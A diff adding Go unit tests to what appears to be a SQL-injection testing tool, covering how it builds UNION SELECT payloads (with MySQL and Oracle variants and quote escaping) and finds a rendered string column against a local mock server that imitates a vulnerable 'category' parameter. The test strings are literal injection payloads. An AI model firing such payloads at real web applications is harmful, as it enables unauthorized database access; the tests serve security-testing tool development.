@@ -190,3 +190,151 @@ func TestDetectReportsNothingOnNonSelect(t *testing.T) {
 		t.Fatalf("Count = %d, want 0", res.Count)
 	}
 }
+
+func TestTextPayloadPlacesLiteralAtPosition(t *testing.T) {
+	got := TextPayload("' ", "-- wXyW", "PostgreSQL", "yZPgAd", 2, 3)
+	if got != "' UNION SELECT NULL,'yZPgAd',NULL-- wXyW" {
+		t.Fatalf("got %q", got)
+	}
+	// Oracle still needs the dummy FROM.
+	got = TextPayload("' ", "-- ", "Oracle", "abc", 1, 2)
+	if got != "' UNION SELECT 'abc',NULL FROM DUAL-- " {
+		t.Fatalf("oracle: got %q", got)
+	}
+}
+
+// A caller-supplied --union-value is not guaranteed to be alphanumeric, and an
+// unescaped quote in it would break out of the literal and corrupt every probe.
+func TestTextPayloadEscapesEmbeddedQuote(t *testing.T) {
+	got := TextPayload("' ", "-- ", "MySQL", "a'b", 1, 1)
+	if got != "' UNION SELECT 'a''b'-- " {
+		t.Fatalf("got %q", got)
+	}
+}
+
+// A digit-leading token can be read as a number by a lenient back end, which
+// would make a numeric column look string-compatible.
+func TestRandomProbeValueIsLettersOnly(t *testing.T) {
+	for i := 0; i < 50; i++ {
+		v := randomProbeValue()
+		if v == "" {
+			t.Fatal("empty probe value")
+		}
+		for _, r := range v {
+			if (r < 'a' || r > 'z') && (r < 'A' || r > 'Z') {
+				t.Fatalf("non-letter %q in probe value %q", r, v)
+			}
+		}
+	}
+}
+
+// textTarget stands in for `SELECT num, txt, num FROM ...`: the middle column
+// takes a string and is rendered, the outer two are numeric and error.
+// Column 3 is a variant -- it accepts the string but the template drops it.
+func textTarget(stringCols map[int]bool, renderedCols map[int]bool) *httptest.Server {
+	re := regexp.MustCompile(`(?i)UNION\s+SELECT\s+(.+?)(?:\s+FROM\s+DUAL)?(?:--.*)?$`)
+	return httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		v := r.URL.Query().Get("category")
+		m := re.FindStringSubmatch(v)
+		if m == nil {
+			_, _ = w.Write([]byte("<html><body>rows: gift</body></html>"))
+			return
+		}
+		var shown []string
+		for i, col := range strings.Split(m[1], ",") {
+			col = strings.TrimSpace(col)
+			if col == "NULL" {
+				continue
+			}
+			if !stringCols[i+1] {
+				w.WriteHeader(http.StatusInternalServerError)
+				_, _ = w.Write([]byte("You have an error in your SQL syntax; check the manual " +
+					"that corresponds to your MySQL server version"))
+				return
+			}
+			if renderedCols[i+1] {
+				shown = append(shown, strings.Trim(col, "'"))
+			}
+		}
+		_, _ = w.Write([]byte("<html><body>rows: gift " + strings.Join(shown, " ") + "</body></html>"))
+	}))
+}
+
+func TestDetectTextColumnFindsTheRenderedStringColumn(t *testing.T) {
+	srv := textTarget(map[int]bool{2: true, 3: true}, map[int]bool{2: true})
+	defer srv.Close()
+
+	cfg := config.DefaultConfig()
+	cfg.URL = srv.URL + "/filter?category=Gifts"
+	rs := config.NewRunState()
+	client, err := request.NewClient("", true, cfg.Timeout)
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := DetectTextColumn(context.Background(), cfg, rs, client, Ctx{
+		Inject: inject.InjectCtx{
+			URL:           cfg.URL,
+			Parameter:     request.Parameter{Key: "category", Value: "Gifts"},
+			InjectionType: "GET",
+			Backend:       "MySQL",
+		},
+		Base:    &request.HTTPResponse{StatusCode: 200},
+		Prefix:  "' ",
+		Suffix:  "-- ",
+		Backend: "MySQL",
+	}, 3, "yZPgAd")
+	if err != nil {
+		t.Fatalf("DetectTextColumn: %v", err)
+	}
+	if len(res.Columns) != 1 || res.Columns[0] != 2 {
+		t.Errorf("Columns = %v, want [2]", res.Columns)
+	}
+	// Column 3 takes the string but is never printed: usable for neither the
+	// lab's purpose nor an operator's, and it must not be reported as if it were.
+	if len(res.ParsedOnly) != 1 || res.ParsedOnly[0] != 3 {
+		t.Errorf("ParsedOnly = %v, want [3]", res.ParsedOnly)
+	}
+	if !strings.Contains(res.Payload, "NULL,'yZPgAd',NULL") {
+		t.Errorf("Payload = %q", res.Payload)
+	}
+}
+
+// Nothing renders: the caller has to hear "no", not the first column that parsed.
+func TestDetectTextColumnReportsNothingWhenNoColumnRenders(t *testing.T) {
+	srv := textTarget(map[int]bool{1: true, 2: true, 3: true}, map[int]bool{})
+	defer srv.Close()
+
+	cfg := config.DefaultConfig()
+	cfg.URL = srv.URL + "/filter?category=Gifts"
+	client, _ := request.NewClient("", true, cfg.Timeout)
+	res, err := DetectTextColumn(context.Background(), cfg, config.NewRunState(), client, Ctx{
+		Inject: inject.InjectCtx{
+			URL:           cfg.URL,
+			Parameter:     request.Parameter{Key: "category", Value: "Gifts"},
+			InjectionType: "GET",
+		},
+		Base:   &request.HTTPResponse{StatusCode: 200},
+		Prefix: "' ", Suffix: "-- ", Backend: "MySQL",
+	}, 3, "yZPgAd")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(res.Columns) != 0 {
+		t.Errorf("Columns = %v, want none", res.Columns)
+	}
+	if len(res.ParsedOnly) != 3 {
+		t.Errorf("ParsedOnly = %v, want all three", res.ParsedOnly)
+	}
+	if res.Payload != "" {
+		t.Errorf("Payload = %q, want empty", res.Payload)
+	}
+}
+
+func TestDetectTextColumnNeedsAColumnCount(t *testing.T) {
+	cfg := config.DefaultConfig()
+	client, _ := request.NewClient("", true, cfg.Timeout)
+	if _, err := DetectTextColumn(context.Background(), cfg, config.NewRunState(), client,
+		Ctx{}, 0, "x"); err == nil {
+		t.Fatal("expected an error when the column count is unknown")
+	}
+}
